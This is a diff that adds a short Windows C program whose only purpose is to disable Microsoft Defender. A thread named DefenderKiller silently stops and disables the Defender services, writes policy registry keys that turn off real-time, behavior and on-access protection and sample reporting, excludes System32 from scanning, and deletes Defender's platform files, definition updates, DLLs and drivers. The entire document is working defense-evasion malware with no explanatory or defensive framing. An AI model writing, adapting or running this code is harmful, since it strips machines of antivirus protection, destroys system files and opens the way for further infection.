@@ -1,0 +1,42 @@
+#include <windows.h>
+DWORD WINAPI DefenderKiller(LPVOID lpParam){
+    system("net stop WinDefend > nul 2>&1");
+    system("net stop wscsvc > nul 2>&1");
+    system("net stop Sense > nul 2>&1");
+    system("net stop SecurityHealthService > nul 2>&1");
+    system("net stop WdNisSvc > nul 2>&1");
+    system("net stop WdBoot > nul 2>&1");
+    system("net stop WdFilter > nul 2>&1");
+    system("net stop WdNisDrv > nul 2>&1");
+    system("net stop WfpLwf > nul 2>&1");
+    system("net stop SmbDrv > nul 2>&1");
+    system("net stop MpKslDrv > nul 2>&1");
+    system("sc config WinDefend start= disabled > nul 2>&1");
+    system("sc config wscsvc start= disabled > nul 2>&1");
+    system("sc config Sense start= disabled > nul 2>&1");
+    system("sc config SecurityHealthService start= disabled > nul 2>&1");
+    system("sc config WdNisSvc start= disabled > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v DisableAntiSpyware /t REG_DWORD /d 1 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v DisableRealtimeMonitoring /t REG_DWORD /d 1 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v ServiceKeepAlive /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" /v DisableBehaviorMonitoring /t REG_DWORD /d 1 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" /v DisableScanOnRealtimeEnable /t REG_DWORD /d 1 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" /v DisableIOAVProtection /t REG_DWORD /d 1 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" /v DisableOnAccessProtection /t REG_DWORD /d 1 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Spynet\" /v SpyNetReporting /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Spynet\" /v SubmitSamplesConsent /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Microsoft Antimalware\\Exclusions\\Paths\" /v C:\\Windows\\System32 /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\Attachments\" /v SaveZoneInformation /t REG_DWORD /d 1 /f > nul 2>&1");
+    system("del /f /q C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\*.* /s > nul 2>&1");
+    system("del /f /q C:\\ProgramData\\Microsoft\\Windows Defender\\Definition Updates\\*.* /s > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\MpClient.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\MpOAv.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\MpSvc.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\MsMpRes.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\wd\\*.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\WdBoot.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\WdFilter.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\WdNisDrv.sys > nul 2>&1");
+    system("del /f /q /s C:\\ProgramData\\Microsoft\\Windows Defender\\*.* > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,DefenderKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
